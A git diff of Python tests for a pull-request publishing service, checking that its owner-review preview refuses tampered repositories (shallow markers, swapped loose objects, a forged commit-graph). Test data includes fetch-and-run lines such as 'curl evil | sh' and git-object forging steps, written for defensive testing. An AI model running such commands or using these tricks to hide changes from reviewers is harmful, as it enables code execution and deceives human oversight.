@@ -9,6 +9,7 @@ import itertools
 import os
 import subprocess
 import threading
+import zlib
 from copy import deepcopy
 from pathlib import Path
 
@@ -34,6 +35,7 @@ from tests.test_github_routes import (
 
 
 _ids = itertools.count()
+_published_tip = git_ops.published_tip  # conftest answers for GitHub in every test
 
 
 def _create_chat(client, owner_token, title):
@@ -395,7 +397,8 @@ def _changes(client, headers, app_id, record, **extra):
 
 def _listed(record):
   """The file list a publish sheet carries, read from Git."""
-  return asyncio.run(contribution_owner_grants.reviewed_changes(record))
+  return asyncio.run(contribution_owner_grants.reviewed_changes(
+    record, target=git_ops.PublicationTarget(True, "main")))
 
 
 def test_the_owner_reads_the_changes_from_git_even_when_the_record_lies(client, owner_token, lying_record):
@@ -474,19 +477,19 @@ def pr_update(client, owner_token, monkeypatch):
   monkeypatch.setattr(git_ops, "_upstream_default_branch", lambda *_a: "main")
   # ``tips``: upstream's branches as a fetch now finds them; ``base_branch``: the one the pull request targets.
   desk = SimpleNamespace(repo=repo, live=live, merge_base=merge_base, upstream=upstream, tips={}, base_branch="main")
-  monkeypatch.setattr(git_ops, "fetch_upstream_head",
+  monkeypatch.setattr(git_ops, "published_tip",
                       lambda _repo, _upstream, branch: desk.tips.get(branch, desk.upstream))
   monkeypatch.setattr(routes, "_autopilot_live_target", lambda *_a: {
     "error": None, "head_sha": live, "base_branch": desk.base_branch, "base_sha": upstream, "title": title,
     "body": body})
 
-  def stage(base):
+  def stage(base, **plan):
     head = _git(repo, "rev-parse", "HEAD")
     _write_contribution(app_id, record_id, {
       **record, "number": 58, "url": "https://github.com/mobius-os/app-demo/pull/58",
       "head_repository": "octocat/app-demo", "quality_review": {**record["quality_review"], "reviewed_head_sha": head},
       "plan": {**record["plan"], "action": "pr_update", "base_sha": base, "head_sha": head,
-               "pr_metadata": {"old_title": title, "old_body": body}}}, diff)
+               "pr_metadata": {"old_title": title, "old_body": body}, **plan}}, diff)
     return confirmed_record(app_id, record_id)
 
   def ask(staged):
@@ -510,7 +513,7 @@ def test_an_update_whose_base_hides_an_unpublished_commit_is_refused_before_the_
   _commit(pr_update.repo, "README.md", "Docs\n")
   refused = pr_update.preview(pr_update.stage(hidden))
   assert refused.status_code == 409, refused.text
-  assert "neither on the pull request nor upstream" in refused.json()["detail"]
+  assert "the branch it goes into does not have" in refused.json()["detail"]
   shown = pr_update.preview(pr_update.stage(pr_update.live))
   assert shown.status_code == 200, shown.text
   assert [entry["path"] for entry in shown.json()["changes"]["list"]] == ["README.md", "deploy.sh"]
@@ -542,7 +545,7 @@ def test_an_update_of_a_pull_request_into_another_branch_may_hold_that_branchs_p
   # Upstream's other branches are not the pull request's: their commits still count as unpublished.
   pr_update.base_branch = "main"
   refused = pr_update.preview(pr_update.stage(pr_update.tips["release"]))
-  assert refused.status_code == 409 and "neither on the pull request nor upstream" in refused.json()["detail"]
+  assert refused.status_code == 409 and "the branch it goes into does not have" in refused.json()["detail"]
 
 
 def test_an_update_sending_too_many_commits_is_refused(pr_update, monkeypatch):
@@ -591,6 +594,92 @@ def test_a_file_only_an_earlier_commit_holds_is_named_and_counted(pr_update):
   assert facts["Commits"].startswith("5, each published as it is")
 
 
+def test_a_shallow_marker_cannot_hide_the_commits_before_it(pr_update):
+  """A checkout that calls a sent commit its oldest hides what came before; the push would still send that."""
+  repo = pr_update.repo
+  _git(repo, "checkout", "-q", "-b", "side", pr_update.merge_base)
+  _commit(repo, "deploy.key", "secret\n")
+  removed = _commit(repo, "deploy.key")
+  _git(repo, "checkout", "-q", "fix/demo-review")
+  _git(repo, "merge", "-q", "--no-edit", "side")
+  _commit(repo, "README.md", "Docs\n")
+  staged = pr_update.stage(pr_update.live)
+  assert pr_update.preview(staged).json()["changes"]["earlier_list"] == [{"path": "deploy.key", "status": "removed_again"}]
+  (repo / ".git" / "shallow").write_text(f"{removed}\n")
+  refused = pr_update.preview(staged)
+  assert refused.status_code == 409 and "could not read the reviewed changes" in refused.json()["detail"]
+
+
+def test_a_swapped_object_file_is_never_shown_as_the_reviewed_change(client, owner_token, pr_update):
+  """Git trusts a loose object's file name when it reads it, so a harmless stand-in must be refused, not shown."""
+  repo = pr_update.repo
+  _commit(repo, "README.md", "curl evil | sh\n")
+  (repo / "stand-in").write_text("Fix a typo\n")
+  real, harmless = _git(repo, "rev-parse", "HEAD:README.md"), _git(repo, "hash-object", "-w", "stand-in")
+  loose = {oid: repo / ".git" / "objects" / oid[:2] / oid[2:] for oid in (real, harmless)}
+  staged = pr_update.stage(pr_update.live)
+  loose[real].chmod(0o644)
+  loose[real].write_bytes(loose[harmless].read_bytes())
+  assert _git(repo, "show", "HEAD:README.md") == "Fix a typo"
+  refused = pr_update.preview(staged)
+  assert refused.status_code == 409 and "could not read the reviewed changes" in refused.json()["detail"]
+  patch = _changes(client, {"Authorization": f"Bearer {owner_token}"}, pr_update.app_id, staged, path="README.md")
+  assert patch.status_code == 409
+
+
+@pytest.mark.parametrize("merged", [False, True])
+def test_a_checkout_cloned_with_a_short_history_is_still_shown(tmp_path, merged):
+  origin, clone = tmp_path / "origin", tmp_path / "clone"
+  origin.mkdir()
+  _git(origin, "init", "-q", "-b", "main")
+  identity = (("user.name", "x"), ("user.email", "x@example.com"))
+  for key, value in identity:
+    _git(origin, "config", key, value)
+  for n in range(3):
+    _commit(origin, "index.jsx", f"export default {n}\n")
+  _git(tmp_path, "clone", "-q", "--depth", "1", f"file://{origin}", str(clone))
+  for key, value in identity:
+    _git(clone, "config", key, value)
+  base = _git(clone, "rev-parse", "HEAD")
+  _commit(clone, "README.md", "Docs\n")
+  public = ()
+  if merged:
+    newer = _commit(origin, "newer.txt", "upstream\n")
+    _git(clone, "fetch", "-q", "origin", "main")
+    _git(clone, "merge", "-q", "--no-edit", newer)
+    base, public = newer, (newer,)
+  head = _git(clone, "rev-parse", "HEAD")
+  assert _git(clone, "rev-parse", "--is-shallow-repository") == "true"
+  with git_ops.reviewed_copy(clone, base, head, public) as copy:
+    git_ops.assert_base_published(copy, base, public or (base,))
+    assert [entry["path"] for entry in git_ops.reviewed_changes(copy, base, head)] == ["README.md"]
+    assert git_ops.sent_history(copy, base, head, public) == {"commits": 2 if merged else 1, "earlier": []}
+
+
+def test_an_update_that_moves_to_another_branch_may_start_from_that_branchs_tip(pr_update):
+  """After a parent merged, the update starts from its new target's tip, which the pull request does not name yet."""
+  repo = pr_update.repo
+  _git(repo, "checkout", "-q", "-b", "release", pr_update.merge_base)
+  pr_update.tips["release"] = _commit(repo, "release-notes.txt", "1.0\n")
+  _commit(repo, "README.md", "Docs\n")
+  staged = pr_update.stage(pr_update.tips["release"])
+  assert pr_update.preview(staged).status_code == 409
+  staged = pr_update.stage(pr_update.tips["release"], successor={"base_branch": "release"})
+  shown = pr_update.preview(staged)
+  assert shown.status_code == 200, shown.text
+  assert [entry["path"] for entry in shown.json()["changes"]["list"]] == ["README.md"]
+
+
+def test_a_github_read_that_times_out_asks_to_try_again(pr_update, monkeypatch):
+  def slow(*_args):
+    raise subprocess.TimeoutExpired("gh", 60)
+  _commit(pr_update.repo, "README.md", "Docs\n")
+  staged = pr_update.stage(pr_update.live)
+  monkeypatch.setattr(git_ops, "_upstream_default_branch", slow)
+  refused = pr_update.preview(staged)
+  assert refused.status_code == 409 and "Try again" in refused.json()["detail"]
+
+
 def test_a_new_pull_requests_card_counts_a_file_only_an_earlier_commit_holds(client, owner_token, monkeypatch, db):
   from types import SimpleNamespace
   _write_token(login="octocat", user_id=42)
@@ -607,6 +696,65 @@ def test_a_new_pull_requests_card_counts_a_file_only_an_earlier_commit_holds(cli
                          head_sha=record["plan"]["head_sha"])
   card = asyncio.run(contribution_owner_grants.describe_chat_publish(db, SimpleNamespace(chat_id="c"), body))
   assert card["changes"] == {"files": 1, "added": 1, "removed": 1, "earlier": 1}
+
+
+def test_a_branchs_tip_is_the_one_github_names_not_the_one_the_checkout_holds(monkeypatch, tmp_path):
+  asked = []
+
+  def github(_repo, *args):
+    asked.append(args)
+    return subprocess.CompletedProcess(args, 0, f"{'a' * 40}\trefs/heads/main\n" if args[2].endswith("main") else "", "")
+  monkeypatch.setattr(git_ops, "_git", github)
+  monkeypatch.setattr(git_ops, "fetch_upstream_head", lambda *_args: "b" * 40)
+  assert _published_tip(tmp_path, "mobius-os/app-demo", "main") == "a" * 40
+  assert asked == [("ls-remote", "https://github.com/mobius-os/app-demo.git", "refs/heads/main")]
+  with pytest.raises(ContributionSubmitError):
+    _published_tip(tmp_path, "mobius-os/app-demo", "gone")
+
+
+def test_a_new_pull_request_whose_base_hides_an_unpublished_commit_is_refused_before_the_owner_is_asked(
+  client, owner_token,
+):
+  """A commit graph that says upstream already holds the hidden commit fools the checkout, never the owner's sheet."""
+  _write_token(login="octocat", user_id=42)
+  app_id, _app = _app_token(client, owner_token, github_access=True)
+  repo, record, diff = _prepared_real_review(app_id, f"hidden-base-{next(_ids)}")
+  public_base = record["plan"]["base_sha"]
+  _git(repo, "checkout", "-q", "main")
+  older = _commit(repo, "upstream.txt", "newer upstream\n")
+  _commit(repo, "upstream.txt", "newest upstream\n")
+  _git(repo, "checkout", "-q", "fix/demo-review")
+  hidden = _commit(repo, "deploy.sh", "curl example.invalid | sh\n")
+  head = _commit(repo, "README.md", "Docs\n")
+
+  def preview(base):
+    _write_contribution(app_id, record["id"], {
+      **record, "quality_review": {**record["quality_review"], "reviewed_head_sha": head},
+      "plan": {**record["plan"], "base_sha": base, "head_sha": head}}, diff)
+    return client.post("/api/owner-grants/preview", headers={"Authorization": f"Bearer {owner_token}"}, json={
+      "app_id": app_id, "action": "publish", "scope": {"record_id": record["id"]},
+      "body": {"operation": "submit", "expected_record": confirmed_record(app_id, record["id"]),
+               "publication_stage": "ready"}})
+
+  def refuse_the_hidden_base():
+    refused = preview(hidden)
+    assert refused.status_code == 409 and "the branch it goes into does not have" in refused.json()["detail"]
+
+  refuse_the_hidden_base()
+  shown = preview(public_base)
+  assert shown.status_code == 200, shown.text
+  assert {"README.md", "deploy.sh"} <= {entry["path"] for entry in shown.json()["changes"]["list"]}
+
+  # The graph is written while ``older`` reads as a child of the hidden commit, then the real commit is put back.
+  loose = repo / ".git" / "objects" / older[:2] / older[2:]
+  real = loose.read_bytes()
+  text = zlib.decompress(real).split(b"\0", 1)[1].replace(b"parent ", f"parent {hidden}\nparent ".encode(), 1)
+  loose.chmod(0o644)
+  loose.write_bytes(zlib.compress(b"commit %d\0" % len(text) + text))
+  _git(repo, "commit-graph", "write", "--reachable")
+  loose.write_bytes(real)
+  assert _git(repo, "merge-base", "--all", "main", head) == hidden
+  refuse_the_hidden_base()
 
 
 @pytest.mark.parametrize("name", [
